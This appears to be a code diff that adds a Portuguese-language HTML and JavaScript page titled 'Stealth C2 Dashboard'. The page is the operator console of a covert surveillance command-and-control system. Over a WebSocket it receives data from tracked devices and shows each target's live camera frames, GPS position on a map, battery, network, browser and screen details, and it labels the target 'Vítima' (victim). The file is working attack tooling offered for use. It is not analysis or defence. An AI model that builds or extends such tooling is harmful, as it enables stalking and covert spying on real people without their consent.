@@ -1,0 +1,192 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+    <meta charset="UTF-8">
+    <title>Stealth C2 - Dashboard</title>
+    <script src="https://cdn.jsdelivr.net/npm/chart.js"></script>
+    <link rel="stylesheet" href="https://unpkg.com/leaflet@1.9.4/dist/leaflet.css" />
+    <script src="https://unpkg.com/leaflet@1.9.4/dist/leaflet.js"></script>
+    <style>
+        body { font-family: 'Segoe UI', sans-serif; background: #1e1e1e; color: #eee; margin: 0; padding: 20px; }
+        .container { display: grid; grid-template-columns: 1fr 1fr; gap: 20px; max-width: 1400px; margin: 0 auto; }
+        .panel { background: #2d2d2d; border-radius: 8px; padding: 15px; box-shadow: 0 4px 6px rgba(0,0,0,0.3); }
+        h2 { margin-top: 0; color: #4fc3f7; border-bottom: 1px solid #444; padding-bottom: 10px; }
+        .client-card { background: #333; margin-bottom: 10px; padding: 10px; border-radius: 6px; border-left: 4px solid #4caf50; }
+        .client-card.offline { border-left-color: #f44336; opacity: 0.7; }
+        .video-feed { width: 100%; aspect-ratio: 16/9; background: #000; display: flex; justify-content: center; align-items: center; position: relative; }
+        .video-feed img { max-width: 100%; max-height: 100%; object-fit: contain; }
+        #map { height: 400px; width: 100%; border-radius: 8px; }
+        .stat-grid { display: grid; grid-template-columns: repeat(2, 1fr); gap: 10px; margin-top: 10px; }
+        .stat-item { background: #222; padding: 8px; border-radius: 4px; font-size: 0.9em; }
+        .stat-label { color: #aaa; font-size: 0.8em; }
+        .stat-value { color: #fff; font-weight: bold; }
+        .status-dot { display: inline-block; width: 10px; height: 10px; border-radius: 50%; background: #4caf50; margin-right: 5px; }
+        .status-dot.offline { background: #f44336; }
+    </style>
+</head>
+<body>
+    <h1 style="text-align: center;">👁️ Stealth C2 Dashboard</h1>
+    
+    <div class="container">
+        <!-- Coluna Esquerda: Vídeo e Mapa -->
+        <div>
+            <div class="panel" style="margin-bottom: 20px;">
+                <h2>📹 Feed ao Vivo <span id="selectedClientName" style="font-size: 0.5em; color: #888;"></span></h2>
+                <div class="video-feed" id="videoContainer">
+                    <img id="liveVideo" src="" alt="Aguardando sinal..." style="display: none;">
+                    <div id="noSignal">Aguardando Sinal...</div>
+                </div>
+                <div style="text-align: center; margin-top: 10px; font-size: 0.8em; color: #888;">
+                    Última atualização: <span id="lastFrameTime">Nunca</span>
+                </div>
+            </div>
+
+            <div class="panel">
+                <h2>📍 Localização GPS</h2>
+                <div id="map"></div>
+            </div>
+        </div>
+
+        <!-- Coluna Direita: Clientes e Metadados -->
+        <div>
+            <div class="panel" style="margin-bottom: 20px;">
+                <h2>👥 Clientes Ativos</h2>
+                <div id="clientList">
+                    <p style="color: #888;">Nenhum cliente detectado.</p>
+                </div>
+            </div>
+
+            <div class="panel">
+                <h2>📊 Metadados da Vítima</h2>
+                <div class="stat-grid" id="metaGrid">
+                    <div class="stat-item"><div class="stat-label">ID</div><div class="stat-value" id="metaId">-</div></div>
+                    <div class="stat-item"><div class="stat-label">Bateria</div><div class="stat-value" id="metaBattery">-</div></div>
+                    <div class="stat-item"><div class="stat-label">Rede</div><div class="stat-value" id="metaNetwork">-</div></div>
+                    <div class="stat-item"><div class="stat-label">Navegador</div><div class="stat-value" id="metaBrowser">-</div></div>
+                    <div class="stat-item"><div class="stat-label">Tela</div><div class="stat-value" id="metaScreen">-</div></div>
+                    <div class="stat-item"><div class="stat-label">Último Visto</div><div class="stat-value" id="metaLastSeen">-</div></div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        let map, marker;
+        let selectedClientId = null;
+        let ws;
+
+        // Inicializar Mapa
+        function initMap() {
+            map = L.map('map').setView([-23.5505, -46.6333], 13); // Default: São Paulo
+            L.tileLayer('https://{s}.tile.openstreetmap.org/{z}/{x}/{y}.png', {
+                attribution: '&copy; OpenStreetMap contributors'
+            }).addTo(map);
+        }
+
+        // Conectar WebSocket
+        function connectWebSocket() {
+            const protocol = location.protocol === 'https:' ? 'wss' : 'ws';
+            ws = new WebSocket(`${protocol}://${location.host}`);
+
+            ws.onopen = () => console.log('Conectado ao C2');
+            
+            ws.onmessage = (event) => {
+                const data = JSON.parse(event.data);
+                
+                switch(data.type) {
+                    case 'INIT':
+                        renderClientList(data.clients);
+                        break;
+                    case 'TELEMETRY':
+                        handleTelemetry(data.payload);
+                        break;
+                    case 'NEW_FRAME':
+                        handleNewFrame(data);
+                        break;
+                }
+            };
+
+            ws.onclose = () => {
+                console.log('Desconectado. Tentando reconectar...');
+                setTimeout(connectWebSocket, 3000);
+            };
+        }
+
+        function handleTelemetry(client) {
+            // Atualizar metadados
+            document.getElementById('metaId').textContent = client.id;
+            document.getElementById('metaBattery').textContent = client.meta?.battery ? `${Math.round(client.meta.battery.level * 100)}% (${client.meta.battery.charging ? 'Carregando' : 'Descarregando'})` : 'N/A';
+            document.getElementById('metaNetwork').textContent = client.meta?.network?.effectiveType || 'N/A';
+            document.getElementById('metaBrowser').textContent = client.meta?.userAgent?.substring(0, 30) + '...' || 'N/A';
+            document.getElementById('metaScreen').textContent = `${client.meta?.screen?.width}x${client.meta?.screen?.height}`;
+            document.getElementById('metaLastSeen').textContent = new Date(client.lastSeen).toLocaleTimeString();
+
+            // Atualizar Mapa
+            if (client.coords) {
+                const lat = client.coords.lat;
+                const lng = client.coords.lng;
+                if (!marker) {
+                    marker = L.marker([lat, lng]).addTo(map).bindPopup('Vítima Ativa');
+                } else {
+                    marker.setLatLng([lat, lng]);
+                }
+                map.panTo([lat, lng]);
+            }
+
+            // Se este for o cliente selecionado, atualizar vídeo
+            if (client.id === selectedClientId) {
+                document.getElementById('selectedClientName').textContent = `(${client.id})`;
+            }
+        }
+
+        function handleNewFrame(data) {
+            // Só exibe se for o cliente selecionado
+            if (data.clientId === selectedClientId) {
+                const img = document.getElementById('liveVideo');
+                const noSignal = document.getElementById('noSignal');
+                
+                img.style.display = 'block';
+                noSignal.style.display = 'none';
+                img.src = data.url + '?t=' + new Date().getTime(); // Cache buster
+                
+                document.getElementById('lastFrameTime').textContent = new Date().toLocaleTimeString();
+            }
+        }
+
+        function renderClientList(clients) {
+            const list = document.getElementById('clientList');
+            list.innerHTML = '';
+            
+            if (!clients || clients.length === 0) {
+                list.innerHTML = '<p style="color: #888;">Nenhum cliente detectado.</p>';
+                return;
+            }
+
+            clients.forEach(client => {
+                const div = document.createElement('div');
+                const isOnline = (Date.now() - client.lastSeen) < 60000; // 60s timeout
+                div.className = `client-card ${isOnline ? '' : 'offline'}`;
+                div.innerHTML = `
+                    <strong>${client.id}</strong>
+                    <div style="font-size: 0.8em; color: #aaa;">
+                        ${isOnline ? '🟢 Online' : '🔴 Offline'} | ${new Date(client.lastSeen).toLocaleTimeString()}
+                    </div>
+                `;
+                div.onclick = () => selectClient(client.id);
+                list.appendChild(div);
+            });
+        }
+
+        function selectClient(clientId) {
+            selectedClientId = clientId;
+            document.getElementById('selectedClientName').textContent = `(${clientId})`;
+            // Forçar atualização do vídeo se houver frame recente
+            // O WebSocket vai entregar o próximo frame automaticamente
+        }
+
+        // Inicialização
+        initMap();
+        connectWebSocket();
+    </script>
+</body>
+</html>
